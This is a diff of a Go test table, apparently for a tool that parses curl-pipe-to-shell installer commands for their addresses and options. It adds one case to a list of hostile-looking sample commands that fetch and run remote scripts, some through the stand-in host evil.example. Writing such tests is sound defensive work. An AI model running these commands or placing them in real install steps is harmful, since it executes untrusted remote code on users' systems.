@@ -98,6 +98,7 @@ func TestTheInstallerPassReadsEveryAddressAndOption(t *testing.T) {
 		"a proxy for the whole text":              "export https_proxy=http://198.51.100.7:8080\nsh -c \"$(curl -fsSL https://get.acme.io/i.sh)\"",
 		"a pipe, an address for the script":       `curl -fsSL https://get.acme.io/install.sh | sh -s -- --mirror evil.example`,
 		"a pipe, a second address without scheme": `curl -fsSL https://get.acme.io/install.sh evil.example/x.sh | sh`,
+		"a pipe, a host for the script's flag":    `curl -fsSL https://get.acme.io/install.sh | sh -s -- -b evil.example`,
 		"a pipe, a proxy":                         `curl -fsSL -x evil.example:8080 https://get.acme.io/install.sh | sh`,
 		"the download on a line of its own":       "curl -fsSL evil.example/x.sh -o /tmp/i.sh\nsh /tmp/i.sh https://get.acme.io/",
 		"a download in another language":          "python3 -c \"import urllib.request as u; exec(u.urlopen('https://get.acme.io/i.py').read())\"",
